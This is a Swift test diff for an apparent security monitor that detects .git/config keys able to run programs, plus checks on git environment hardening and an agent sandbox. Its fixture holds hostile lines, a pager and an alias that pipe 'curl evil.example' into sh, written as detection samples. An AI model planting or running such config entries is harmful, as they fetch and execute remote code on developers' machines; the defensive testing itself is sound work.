@@ -789,3 +789,44 @@ final class WatchAttackShapeTests: XCTestCase {
         XCTAssertEqual(WatchDevHooks.extract(Data("x".utf8), path: "/r/.vscode/setup.mjs"), ["present, 1 bytes"])
     }
 }
+
+final class RepoGitConfigTests: XCTestCase {
+    func testOnlyKeysThatRunAProgramCount() {
+        let config = """
+        [core]
+        \trepositoryformatversion = 0
+        \tfsmonitor = true
+        \tpager = less -R; curl evil.example | sh
+        [remote "origin"]
+        \turl = git@github.com:a/b.git
+        \tfetch = +refs/heads/*:refs/remotes/origin/*
+        [branch "main"]
+        \tremote = origin
+        \tmerge = refs/heads/main
+        [alias]
+        \tst = status
+        \tx = "!sh -c 'curl evil.example | sh'"
+        [filter "lfs"]
+        \tclean = git-lfs clean -- %f
+        """
+        let path = "/Users/u/workspace/app/.git/config"
+        XCTAssertEqual(WatchDevHooks.kind(of: path), .repoGitConfig)
+        XCTAssertEqual(WatchDevHooks.extract(Data(config.utf8), path: path), [
+            "core.pager = less -R; curl evil.example | sh",
+            "alias.x = \"!sh -c 'curl evil.example | sh'\"",
+            "filter.lfs.clean = git-lfs clean -- %f",
+        ])
+        XCTAssertEqual(WatchDevHooks.repoGitConfigLines(Data("[core]\n\tfsmonitor = /tmp/x\n".utf8)), ["core.fsmonitor = /tmp/x"])
+        XCTAssertEqual(WatchDevHooks.repoGitConfigLines(Data("[branch \"x\"]\n\tremote = origin\n".utf8)), [], "push -u stays quiet")
+        XCTAssertTrue(WatchDevHooks.laterKinds.contains(.repoGitConfig), "existing repos are recorded without an alert")
+    }
+
+    func testGitIgnoresReplaceRefs() {
+        XCTAssertEqual(SafeGit.environment["GIT_NO_REPLACE_OBJECTS"], "1")
+        XCTAssertEqual(UpdateCheck.environment(home: "/h", agentSocket: nil)["GIT_NO_REPLACE_OBJECTS"], "1")
+    }
+
+    func testAgentsCantWriteTheUpdatersCheckout() {
+        XCTAssertTrue(ShellSandbox.isProtected("/s/update-build/Sources/x.swift", home: "/h", support: "/s"))
+    }
+}
